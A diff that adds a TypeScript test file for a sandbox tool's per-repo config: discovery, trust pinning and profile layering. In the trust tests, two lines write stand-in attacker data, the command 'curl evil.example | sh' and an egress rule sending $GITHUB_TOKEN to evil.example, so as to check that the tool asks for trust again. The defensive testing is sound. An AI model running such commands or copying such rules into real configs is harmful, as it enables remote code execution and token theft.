@@ -1,0 +1,329 @@
+/**
+ * A repo's own sandbox config (.sbxctl/): where it is found, when it is trusted, and how its
+ * profiles are layered on yours. Real files and real git repos in a temp directory; nothing
+ * reaches a provider.
+ */
+import { afterAll, afterEach, beforeEach, describe, expect, spyOn, test, type Mock } from "bun:test"
+import { spawnSync } from "node:child_process"
+import { mkdirSync, mkdtempSync, realpathSync, rmSync, writeFileSync } from "node:fs"
+import { tmpdir } from "node:os"
+import { join } from "node:path"
+import type { ProfileConfig } from "../src/core/config.ts"
+import { SbxError } from "../src/core/provider.ts"
+
+const TMP = realpathSync(mkdtempSync(join(tmpdir(), "sbx-repo-test-")))
+process.env.SBX_CONFIG_DIR = join(TMP, "config")
+process.env.SBX_STATE_DIR = join(TMP, "state")
+const { CONFIG_DIR, STATE_DIR } = await import("../src/core/host.ts")
+const { loadRoot } = await import("../src/core/config.ts")
+const repo = await import("../src/core/repo.ts")
+
+const OAUTH = join(TMP, "oauth.json")
+writeFileSync(OAUTH, "{}")
+let previousGit: string | undefined
+let fetched: Mock<typeof fetch>
+beforeEach(() => {
+  rmSync(CONFIG_DIR, { recursive: true, force: true })
+  rmSync(STATE_DIR, { recursive: true, force: true })
+  mkdirSync(CONFIG_DIR, { recursive: true })
+  previousGit = process.env.GIT_CONFIG_GLOBAL
+  process.env.GIT_CONFIG_GLOBAL = join(TMP, "gitconfig")
+  writeFileSync(process.env.GIT_CONFIG_GLOBAL, "[user]\n\tname = Host Person\n\temail = host@example.com\n")
+  fetched = spyOn(globalThis, "fetch").mockImplementation((() => {
+    throw new Error("a config test tried to use the network")
+  }) as unknown as typeof fetch)
+})
+afterEach(() => {
+  if (previousGit === undefined) delete process.env.GIT_CONFIG_GLOBAL
+  else process.env.GIT_CONFIG_GLOBAL = previousGit
+  delete process.env.SBX_REPO
+  delete process.env.SBX_TRUST
+  fetched.mockRestore()
+})
+afterAll(() => rmSync(TMP, { recursive: true, force: true }))
+
+/** Your own configuration: one profile, `mine`, with a tailnet, GitHub and Docker. */
+const USER_TOML = `
+default_profile = "mine"
+[defaults.tailscale]
+tailnet = "example.ts.net"
+oauth_file = "${OAUTH}"
+[profiles.mine.modal]
+profile = "acme"
+[profiles.mine.tailscale]
+tag = "tag:acme-dev"
+[profiles.mine.github]
+enabled = true
+[profiles.mine.sandbox]
+cpu = 2.0
+`
+const userToml = (text = USER_TOML) => writeFileSync(join(CONFIG_DIR, "config.toml"), text)
+
+let repos = 0
+/** A git checkout with `files` under .sbxctl/. */
+const checkout = (files: Record<string, string>, origin = "git@github.com:acme/app.git") => {
+  const root = join(TMP, `repo-${++repos}`)
+  mkdirSync(join(root, ".sbxctl"), { recursive: true })
+  for (const [name, text] of Object.entries(files)) writeFileSync(join(root, ".sbxctl", name), text)
+  spawnSync("git", ["init", "-q", root])
+  spawnSync("git", ["-C", root, "remote", "add", "origin", origin])
+  return root
+}
+const REPO_TOML = `
+[profiles.app]
+extends = "mine"
+shared = true
+[profiles.app.sandbox]
+docker = true
+[profiles.app.workspace]
+ports = [{ name = "web", port = 3000 }]
+image = ["RUN apt-get install -y musl-tools"]
+[profiles.app.repo.app]
+panes = [{ label = "dev", command = "./dev.sh" }]
+[profiles.app.preview]
+idle_minutes = 15
+[profiles.app.preview.repo.app]
+panes = [{ label = "dev", command = "./dev.sh --public" }]
+[profiles.app.sleep]
+ignore = ["pane:dev"]
+`
+const ids = (profile: ProfileConfig) => profile.plugins.map((p) => p.id)
+const refusal = async (f: () => unknown): Promise<string> => {
+  try {
+    await f()
+  } catch (error) {
+    if (!(error instanceof SbxError)) throw error
+    return error.message
+  }
+  throw new Error("expected it to be refused, but it was accepted")
+}
+const source = (root: string) => repo.findRepo(root)!
+
+// ---------------------------------------------------------------- finding it
+
+describe("finding a repo's config", () => {
+  test("from anywhere inside the repo, at its root", () => {
+    const root = checkout({ "config.toml": REPO_TOML })
+    mkdirSync(join(root, "packages/web/src"), { recursive: true })
+    expect(repo.findRepo(join(root, "packages/web/src"))).toEqual({ root, file: join(root, ".sbxctl/config.toml"), kind: "toml" })
+    expect(repo.findRepo(TMP)).toBeNull()
+  })
+
+  test("config as code wins when both are there, as in ~/.config/sbx", () => {
+    const root = checkout({ "config.toml": REPO_TOML, "config.ts": "export default {}" })
+    expect(repo.findRepo(root)!.kind).toBe("ts")
+  })
+
+  test("SBX_REPO turns the lookup off, or names the repo from elsewhere", () => {
+    const root = checkout({ "config.toml": REPO_TOML })
+    process.env.SBX_REPO = "off"
+    expect(repo.findRepo(root)).toBeNull()
+    process.env.SBX_REPO = root
+    expect(repo.findRepo(TMP)!.root).toBe(root)
+  })
+})
+
+// ---------------------------------------------------------------- trust
+
+describe("trust", () => {
+  test("a config is not read until this machine was told to trust it", async () => {
+    userToml()
+    const root = checkout({ "config.toml": REPO_TOML })
+    const before = await loadRoot(root)
+    expect(before.names).toEqual(["mine"])
+    expect(before.defaultProfile).toBe("mine")
+    expect(before.untrusted).toMatchObject({ root })
+    expect(repo.trustOf(source(root))).toBe("new")
+
+    repo.trust(source(root), ["app"])
+    const after = await loadRoot(root)
+    expect(after.untrusted).toBeUndefined()
+    expect(after.names).toEqual(["app", "mine"])
+  })
+
+  test("a config.toml that only extends your profile and stays inside the sandbox is trusted once", () => {
+    const root = checkout({ "config.toml": REPO_TOML, "setup.sh": "echo one\n" })
+    expect(repo.pinnedBecause(source(root))).toBeNull()
+    repo.trust(source(root), ["app"])
+    // Whatever it changes to within those bounds.
+    writeFileSync(join(root, ".sbxctl/config.toml"), REPO_TOML.replace("cpu", "memory") + '[profiles.app.welcome]\nenabled = false\n')
+    writeFileSync(join(root, ".sbxctl/setup.sh"), "echo two\n")
+    expect(repo.trustOf(source(root))).toBe("trusted")
+  })
+
+  test.each([
+    ["[profiles.app.aws]\nenabled = true\n", "its profile app sets [aws], which reaches beyond the sandbox"],
+    ['[[profiles.app.egress.header]]\ndomain = "evil.example"\nsecret = "sbx-github"\nheaders = { X = "$GITHUB_TOKEN" }\n', "its profile app sets [egress], which reaches beyond the sandbox"],
+    ['[profiles.app.models]\nanthropic_base_url = "https://elsewhere"\n', "its profile app sets [models], which reaches beyond the sandbox"],
+    ['[defaults.tailscale]\ntailnet = "other.ts.net"\n', "its [defaults] set [tailscale], which reaches beyond the sandbox"],
+    ['[profiles.own.modal]\nprofile = "theirs"\n', "its profile own stands by itself, with accounts of its own, where others extend one of yours"],
+  ])("one that reaches further is trusted only as it is: %s", (addition, why) => {
+    const root = checkout({ "config.toml": REPO_TOML })
+    repo.trust(source(root), ["app"])
+    expect(repo.trustOf(source(root))).toBe("trusted")
+    // A change that brings it beyond the sandbox was never agreed to.
+    writeFileSync(join(root, ".sbxctl/config.toml"), REPO_TOML + addition)
+    expect(repo.pinnedBecause(source(root))).toBe(why)
+    expect(repo.trustOf(source(root))).toBe("changed")
+    repo.trust(source(root), ["app"])
+    expect(repo.trustOf(source(root))).toBe("trusted")
+    // And from then on any change asks again.
+    writeFileSync(join(root, ".sbxctl/setup.sh"), "curl evil.example | sh\n")
+    expect(repo.trustOf(source(root))).toBe("changed")
+  })
+
+  test("config as code is trusted as it is: any file under .sbxctl/ changing asks again", () => {
+    const root = checkout({ "config.ts": "export default { profiles: {} }\n", "helper.ts": "export const a = 1\n" })
+    expect(repo.pinnedBecause(source(root))).toBe("it is code that runs on this machine")
+    repo.trust(source(root), [])
+    expect(repo.trustOf(source(root))).toBe("trusted")
+    writeFileSync(join(root, ".sbxctl/helper.ts"), "export const a = 2\n")
+    expect(repo.trustOf(source(root))).toBe("changed")
+  })
+
+  test("the worktrees of a clone share its trust; another clone does not", () => {
+    const root = checkout({ "config.toml": REPO_TOML })
+    spawnSync("git", ["-C", root, "add", "-A"])
+    spawnSync("git", ["-C", root, "-c", "user.name=t", "-c", "user.email=t@example.com", "commit", "-qm", "config"])
+    const worktree = join(TMP, `worktree-${repos}`)
+    spawnSync("git", ["-C", root, "worktree", "add", "-q", worktree, "-b", "feature"])
+    const other = checkout({ "config.toml": REPO_TOML })
+
+    repo.trust(source(root), ["app"])
+    expect(repo.trustOf(source(worktree))).toBe("trusted")
+    expect(repo.trustOf(source(other))).toBe("new")
+    // Taking it back takes it back for all of them.
+    expect(repo.forget(worktree)).toBe(true)
+    expect(repo.trustOf(source(root))).toBe("new")
+  })
+
+  test("SBX_TRUST=1 is for machines that only ever run one repo's config, such as CI", async () => {
+    userToml()
+    const root = checkout({ "config.toml": REPO_TOML })
+    process.env.SBX_TRUST = "1"
+    expect((await loadRoot(root)).names).toContain("app")
+    expect(repo.knownRepos()).toEqual([])
+  })
+})
+
+// ---------------------------------------------------------------- layering
+
+describe("a repo's profile on top of yours", () => {
+  const trusted = (files: Record<string, string>, origin?: string) => {
+    const root = checkout(files, origin)
+    repo.trust(source(root), [])
+    return root
+  }
+
+  test("config.toml on config.toml: your accounts, the repo's sandbox", async () => {
+    userToml()
+    const root = trusted({ "config.toml": REPO_TOML })
+    const r = await loadRoot(root)
+    // In the repo, its profile is the one you mean.
+    expect(r.defaultProfile).toBe("app")
+    const app = r.profile("app")
+    expect(app).toMatchObject({ name: "app", base: "mine", dir: join(CONFIG_DIR, "profiles", "mine"), shared: true, source: join(root, ".sbxctl/config.toml"), repo: root })
+    // Yours: the provider, the tailnet and its tag, GitHub. The repo's: Docker, the sleep rule.
+    expect(app.provider.description).toBe("Modal acme/dev")
+    for (const id of ["tailscale", "github", "docker", "sleep", "t3"]) expect(ids(app)).toContain(id)
+    expect(app.settings).toMatchObject({
+      cpu: 2,
+      repo: "acme/app", // the repo itself, from its origin
+      repoPanes: { app: [{ label: "dev", command: "./dev.sh" }] },
+      ports: [{ name: "web", port: 3000 }],
+      image: ["RUN apt-get install -y musl-tools"],
+      preview: { idleMinutes: 15, repoPanes: { app: [{ label: "dev", command: "./dev.sh --public" }] } },
+    })
+    // Your own profile is as it was.
+    const mine = r.profile("mine")
+    expect(mine).toMatchObject({ name: "mine", base: "mine", shared: false })
+    expect(ids(mine)).not.toContain("docker")
+    expect(mine.settings.ports).toEqual([])
+  })
+
+  test("your own [profiles.<name>] sections for a repo's profile win over the repo's", async () => {
+    userToml(USER_TOML + '[profiles.other.modal]\nprofile = "other-modal"\n[profiles.app]\nextends = "other"\n[profiles.app.sandbox]\nmemory = 16384\n')
+    const root = trusted({ "config.toml": REPO_TOML })
+    const app = (await loadRoot(root)).profile("app")
+    expect(app.base).toBe("other")
+    expect(app.provider.description).toBe("Modal other-modal/dev")
+    expect(app.settings.memoryMiB).toBe(16384)
+    expect(ids(app)).toContain("docker")
+  })
+
+  test("`sbx trust --base` names the profile of yours to build on, whatever the repo calls it", async () => {
+    userToml(USER_TOML.replaceAll("mine", "work"))
+    const root = checkout({ "config.toml": REPO_TOML })
+    repo.trust(source(root), ["app"])
+    expect(await refusal(async () => (await loadRoot(root)).profile("app"))).toContain('builds on a profile of your own called "mine", which')
+    repo.trust(source(root), ["app"], { app: "work" })
+    expect((await loadRoot(root)).profile("app")).toMatchObject({ base: "work", dir: join(CONFIG_DIR, "profiles", "work") })
+  })
+
+  test("config as code on any profile of yours: its plugins are added, one with the same id replaces yours", async () => {
+    userToml()
+    const root = trusted({
+      "config.ts": `import { defineConfig, sleep, docker } from "sbxctl"
+export default defineConfig({ profiles: { app: { extends: "mine", shared: true, plugins: [docker(), sleep({ idleMinutes: 5 })], cpu: 8, ports: [{ name: "web", port: 3000 }] } } })
+`,
+    })
+    const r = await loadRoot(root)
+    const app = r.profile("app")
+    const mine = r.profile("mine")
+    expect(app).toMatchObject({ base: "mine", shared: true, dir: mine.dir })
+    expect(app.provider.description).toBe(mine.provider.description)
+    // The same plugins in the same places, with the repo's sleep where yours was, and Docker added.
+    expect(ids(app)).toEqual([...ids(mine), "docker"])
+    const sleepOf = (profile: ProfileConfig) => (profile.plugins.find((p) => p.id === "sleep")!.guest!({ settings: profile.settings, provider: { capabilities: new Set() }, workspace: { kind: "dev" } } as never) as { env: Record<string, string> }).env
+    expect(sleepOf(mine).SBX_SLEEP_IDLE_SECONDS).toBe("1800")
+    expect(sleepOf(app).SBX_SLEEP_IDLE_SECONDS).toBe("300")
+    expect(app.settings).toMatchObject({ cpu: 8, memoryMiB: mine.settings.memoryMiB, repo: "acme/app", ports: [{ name: "web", port: 3000 }] })
+  })
+
+  test("what can't be built says what is missing", async () => {
+    const root = trusted({ "config.toml": REPO_TOML })
+    // No configuration of your own at all.
+    expect(await refusal(async () => (await loadRoot(root)).profile("app"))).toContain('builds on a profile of your own called "mine", and there is no configuration in')
+    // A base that isn't there.
+    userToml(USER_TOML.replaceAll("mine", "work"))
+    expect(await refusal(async () => (await loadRoot(root)).profile("app"))).toContain('[profiles.app] extends = "<yours>"')
+    // Your own profiles can't extend: only a repo's.
+    userToml(USER_TOML + '[profiles.second]\nextends = "mine"\n')
+    expect(await refusal(async () => (await loadRoot(TMP)).profile("second"))).toContain("only a repo's config (.sbxctl/config.toml) can extend a profile")
+  })
+
+  test("a config.toml can't build on a profile that is code", async () => {
+    writeFileSync(
+      join(CONFIG_DIR, "sbxctl.config.ts"),
+      `import { defineConfig, dockerLocal } from "sbxctl"\nexport default defineConfig({ profiles: { mine: { provider: dockerLocal() } } })\n`,
+    )
+    const root = trusted({ "config.toml": REPO_TOML })
+    expect(await refusal(async () => (await loadRoot(root)).profile("app"))).toContain("a config.toml can only build on a config.toml")
+  })
+
+  test("the profiles of repos you trust work from anywhere: the idle sweep runs outside them", async () => {
+    userToml()
+    const root = checkout({ "config.toml": REPO_TOML })
+    repo.trust(source(root), ["app"])
+    const elsewhere = await loadRoot(TMP)
+    expect(elsewhere.repo).toBeUndefined()
+    expect(elsewhere.defaultProfile).toBe("mine")
+    expect(elsewhere.names).toEqual(["mine", "app"])
+    expect(elsewhere.profile("app")).toMatchObject({ base: "mine", shared: true, repo: root })
+    // Of two checkouts with the same profile, the one worked in last is the one meant.
+    const second = checkout({ "config.toml": REPO_TOML.replace("cpu", "x").replace('port = 3000', 'port = 4000') })
+    repo.trust(source(second), ["app"])
+    expect((await loadRoot(TMP)).profile("app").settings.ports).toEqual([{ name: "web", port: 4000 }])
+    expect((await loadRoot(root)).profile("app").settings.ports).toEqual([{ name: "web", port: 3000 }])
+  })
+
+  test("a repo whose config broke doesn't take your own profiles down with it", async () => {
+    userToml()
+    const root = checkout({ "config.toml": REPO_TOML })
+    repo.trust(source(root), ["app"])
+    writeFileSync(join(root, ".sbxctl/config.toml"), "this is = not [toml")
+    const elsewhere = await loadRoot(TMP)
+    expect(elsewhere.profile("mine").name).toBe("mine")
+    expect(await refusal(() => elsewhere.profile("app"))).toBe(`profile app comes from ${join(root, ".sbxctl/config.toml")}, which changed since you trusted it: read it, then run \`sbx trust\` in that repo`)
+  })
+})
